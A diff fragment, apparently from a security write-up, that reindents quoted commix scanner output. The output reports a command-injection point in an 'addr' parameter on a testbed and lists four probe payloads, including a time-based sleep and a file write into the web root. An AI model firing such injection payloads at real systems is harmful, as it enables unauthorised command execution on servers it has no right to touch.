@@ -203,21 +203,21 @@ have) confirms the injection point itself is real:
 ```text
 Identified the following injection point with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: DEV;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: DEV;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: DEV;VUR="$(echo HCYNZS)";if [ ${#VUR} -eq 6 ];then echo QWHKWV;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: DEV;VUR="$(echo HCYNZS)";if [ ${#VUR} -eq 6 ];then echo QWHKWV;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: DEV;VUR=$(echo QDGNVH);VUR1=${#VUR};sleep $((5*(6==$VUR1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: DEV;VUR=$(echo QDGNVH);VUR1=${#VUR};sleep $((5*(6==$VUR1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
 [23:16:43] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
